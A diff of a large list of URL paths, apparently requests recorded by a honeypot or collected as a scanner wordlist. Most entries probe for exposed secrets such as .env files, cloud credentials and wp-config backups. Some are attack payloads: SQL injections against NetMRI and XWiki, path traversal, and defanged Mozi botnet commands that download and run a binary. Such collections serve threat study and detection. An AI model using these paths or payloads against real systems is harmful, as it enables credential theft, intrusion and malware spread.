-apps/sendgrid.env
 appsettings.Development.json.bak?v=18e621136c8270f6
 appsettings.Development.json?v=18e621113ef9ae96
 appsettings.Local.json?v=18e6211375c10fdd
@@ -6255,7 +6294,6 @@ astro.config.mjs?v=18e6211ff88b346e
 astro/.env
 attachments.zip
 auth/.env?v=Xq4xJ
-auth/sendgrid.env
 auth/signin
 auth/v1/health
 authpoint/
@@ -6267,7 +6305,6 @@ aws-secret.yaml?v=18e6211ca8ef07f0
 aws.yml?v=18e6211172f7caeb
 aws/.env?v=18e6211f7d10da3f
 aws/credentials?v=18e621107cbae323
-aws/rekognition/.env.collections
 awstats/.env?v=18e621124373bb6e
 azure-credentials.json
 azure-openai-config.json?v=18e62111e30fa85a
@@ -6280,17 +6317,13 @@ azureauth.json
 azureprofile.json
 b09dvsfv6qpl1f
 b14tozuke7w76p
-back/.env.production
-back/sendgrid.env
 backend.zip
-backend/.env.mo
 backend/.env?v=18e62111ad408f36
 backend/config/default.yml?v=18e621117906b8ca
 backend/config/development.yml?v=18e62111064fe181
 backend/config/settings.yml?v=18e6211107b05315
 backend/login
 backend/mail.php
-backend/sendgrid.env
 backup%252egz
 backup%252ezip
 backup-2020.zip
@@ -6305,7 +6338,6 @@ backup.tar?v=18e6211ca859123f
 backup.zip.bak?v=18e6211c5140165f
 backup.zip?v=18e6211cab1d25c9
 backup/%2eenv?v=uWddx
-backup/.env.old
 backup/.env?v=18e6211ee36f4c0c
 backup/.env?v=uWddx
 backup/.git/
@@ -6320,7 +6352,6 @@ backup_2021.zip
 backup_2022.zip
 backup_2023.zip
 backup_2024.zip
-backups/.env.prod
 backups/.env?v=18e6211ee36474af
 backups/db.sql.gz
 backups/site.tar.gz?v=ugpvm
@@ -6360,6 +6391,7 @@ build.tar.gz
 build.zip
 build/%2eenv?v=13EMu
 build/manifest.json
+buwhudk5a5dzxh
 c/
 c8u97ymrl6z255
 cache/original/../../.env
@@ -6385,7 +6417,6 @@ chatbot/.env?v=18e6211f1825c386
 ci.zip
 ci/%252eenv
 ci/.env?v=z0emT
-ci/cd/.env
 claude-config.json?v=18e62111eee00b8b
 claude/.env?v=18e62111d626ddea
 claude/config.json?v=18e62111d22de5f2
@@ -6453,7 +6484,6 @@ config/database.yml?v=18e6211094615891
 config/deepseek.json?v=18e621108645edf3
 config/default.json?v=18e6211c3e3f2790
 config/elevenlabs.json?v=18e62110973d9455
-config/env/mailjet.env
 config/environments/development.rb
 config/environments/production.rb
 config/environments/staging.rb
@@ -6593,8 +6623,6 @@ default.jhtml
 default.pl
 default.shtml
 demo.zip
-dependencies/sendgrid.env
-deploy.env
 deploy.tar.gz
 deploy.zip
 deploy/.env?v=18e6211f68e514aa
@@ -6607,7 +6635,6 @@ design/assets/js/skel.min.js/.env
 design/assets/js/util.js/.env
 desktop/.env
 dev.zip
-dev/.env.bk
 dev/.env?v=18e621125214986f
 development.yml
 development.zip
@@ -6637,7 +6664,6 @@ documentation/.env
 documents.zip
 doh?dns=_4UBAAABAAAAAAAAA2RvaAhvdmVyc2VhcwMxNzIDMjMzAzE2NQMxMzkIMjAyNjEyMDQEdGVzdAl3aGl0ZWNodW4Ec2hvcAAAAQAB
 doh?dns=o_UBAAABAAAAAAAAA2RvaAhvdmVyc2VhcwMxNzIDMjMzAzE2NQMxMzkIMjAyNjExMTIEdGVzdAl3aGl0ZWNodW4Ec2hvcAAAAQAB
-dotenv.env
 dotnet.zip
 download/backup.zip
 download/file.ext
@@ -6665,7 +6691,6 @@ env/%252eenv
 env/.env?v=18e6211250f2a6d9
 env/.env?v=9Jp7w
 env/.git/config
-environment.env
 environment.js
 environment.yml
 error
@@ -6674,7 +6699,6 @@ error/
 es/_cluster/health
 eshccklq8l0hpe
 etc/.env?v=18e6211f56d690ca
-etc/secrets.env
 events/.env
 export/backup.zip
 export/db.sql.gz
@@ -6706,7 +6730,6 @@ form.html
 form/
 forms/
 fortisandbox/
-framework/sendgrid.env
 frontend.zip
 frontend/.env.local?v=18e6211f308dbcb2
 frontend/.env?v=18e6211f31fc249a
@@ -6862,7 +6885,6 @@ k8s.zip
 k8s/deployment.yaml?v=18e6211fa6db827a
 k8s/secret.yaml
 k8s/secret.yaml?v=18e6211fa6dbdd39
-k8s/secrets.env
 k8s/secrets.yaml?v=18e6211c5fece431
 k8s/secrets.yml
 kafka/.env
@@ -6918,8 +6940,6 @@ laravel/info.php?v=18e6211cc2f10c01
 latest/meta-data/
 latest/meta-data/iam/security-credentials/
 legacy/.env?v=KVPEb
-lib/.env.bak
-lib/.env.old
 lib/.env?v=PNHJA
 lib/azure-openai.js?v=18e6211191296076
 lib/minimax.js?v=18e62112713462a0
@@ -7022,9 +7042,6 @@ mistral/.env?v=18e6211278bae2cc
 mobile/.env
 models
 module/.env
-modules/.env.bak
-modules/.env.old
-modules/.env.save
 modules/pwd.html
 mojo/core/.env
 mongo
@@ -7040,7 +7057,6 @@ my_env/chakaash.py?v=18e6211cc17bad47
 my_env/newsletter.py?v=18e6211cc76c1a34
 my_env/palash.py?v=18e6211cc17004cb
 myadmin?v=18e6211cf7b47326
-myconf.env
 mysite/settings.py
 mysql.sql.gz
 mysql.tar.gz
@@ -7050,7 +7066,6 @@ myvpn?sess=none&hdlc_framing=no&ipv4=1&ipv6=1&Z=none&hostname=none
 n1lnfw9nfnpa75
 n7y65ghab4c88s
 n83rzkzeq7n9z7
-near/.env.wallet
 netlify.toml?v=18e6211e5a181401
 netmri/config/userAdmin/login.tdf?skipjackUsername=admin%22+AND+updatexml(rand(),concat(CHAR(126),NetmriDecrypt((select%20PasswordSecure%20from%20skipjack.ACLUser%20where%20UserName=%22admin%22),%22password%22,1),CHAR(126)),null)--%22&skipjackPassword=anything&weakPassword=true&eulaAccepted=Accept&mode=DO-LOGIN
 new/.env.local?v=18e621125b6c3884
@@ -7185,7 +7200,6 @@ partner/config/config.js?v=18e6211c8e97450a
 password.php
 payments/%2eenv?v=eyny6
 perplexity/.env?v=18e6211242b800ea
-personal/sendgrid.env
 php%252ephp
 php-info.php?v=GZHRZ
 php.php?v=BddwN
@@ -7244,7 +7258,6 @@ production/%2eenv?v=vIQfq
 profiles/%2eenv?v=QzUbp
 profiles/.env?v=QzUbp
 project/%2eenv?v=zNImN
-project/config/.env
 project/settings/production.py
 projects.zip
 proxy/%2eenv?v=hSu38
@@ -7300,7 +7313,6 @@ rest/config
 rest/v1/
 rest/wikis/xwiki/query?q=where%20doc.name=length(%27a%27)*org.apache.logging.log4j.util.Chars.SPACE%20or%201%3C%3E%271%5C%27%27%20union%20select%201,2,3,sleep(7)%20%23%27&type=hql&distinct=0
 rightside/agent/astguiclient.php
-roblox/.env.studio
 routes/.env?v=x2qH0
 rpc/soap-axis/confluenceservice-v1?wsdl
 rsc
@@ -7322,7 +7334,6 @@ s4yn89t6p35uqw
 s4z1do2aazin0k
 s6ayc8m8pizrbc
 salesforce/.env
-samples/.env
 sanctum/csrf-cookie
 sapi/debug/default/view
 scheduler/.env
@@ -7355,7 +7366,6 @@ security/%2eenv?v=2a8Sb
 security/.env?v=2a8Sb
 seed.txt
 seed/.env
-sendgrid.env.production
 sendgrid.json
 server-info
 server-info%252ephp
@@ -7427,7 +7437,6 @@ shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:41886/Mozi.a;chmod+777+Mozi.a;
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:45884/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:51758/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
 shell?cd+/tmp;wget+-q+http://127.0.0.1/a3f8d2/kaizen.mips+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws&&exit;wget+-q+http://127.0.0.1/a3f8d2/kaizen.mpsl+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws&&exit;wget+-q+http://127.0.0.1/a3f8d2/kaizen.arm7+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws&&exit;wget+-q+http://127.0.0.1/a3f8d2/kaizen.arm+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws
-sicherung/.env
 site-backup.zip?v=18e6211c4ee12c48
 site.zip?v=18e6211c5dadc151
 site/.env?v=18e6211266a83631
@@ -7452,19 +7461,14 @@ source.tar.gz
 source/%2eenv?v=6dGBP
 sources.zip
 soy-un-test-1793109733
-spool/.env
 spring.zip
 sql/backup.sql.gz
 sra_%7BBA195980-CD49-458b-9E23-C84EE0ADCD75%7D/
-src/.env.development
-src/.env.old
 src/.env?v=18e6211f35e41269
-src/Server/.env
 src/anthropic.ts?v=18e621113165dd81
 src/api/config.js
 src/config.php
 src/config.py?v=18e6211fb63b24a3
-src/config/.env
 src/main/resources/application-prod.yml
 src/main/resources/application.properties?v=18e6211fe4932bfd
 src/main/resources/application.yml
@@ -7532,7 +7536,6 @@ storage/filesvr.dn?t=vghpI7EToZUDIZDdprSubL3mTZ2:aCLI:8Zra5AOPvX4TEEXlZiueqNysfR
 storage/logs/laravel-old.log?v=18e6211e28de589b
 storage/logs/laravel.log?v=18e62111268c4129
 storage/oauth-private.key
-storage/src/main/resources/.env
 storage/v1/bucket
 store/%252eenv
 streamlit/secrets.toml?v=18e6211e7cb8fee5
@@ -7567,7 +7570,6 @@ task/.env
 tasks/.env
 telnyx.env
 temp/backup.zip
-temp/env/.env
 temp/site.zip
 tenant/%2eenv?v=ygEqj
 tenoaqxfjicxzm
@@ -7731,7 +7733,6 @@ wp-admin/admin-ajax.php?action=wpr_addons_upload_file
 wp-admin/admin-ajax.php?template=../../../../../../../wp-config&value=a&min_symbols=1
 wp-config-sample.php
 wp-config.bak?v=18e6211304a989f8
-wp-config.env
 wp-config.orig
 wp-config.original
 wp-config.php.1?v=18e621133432b5bf
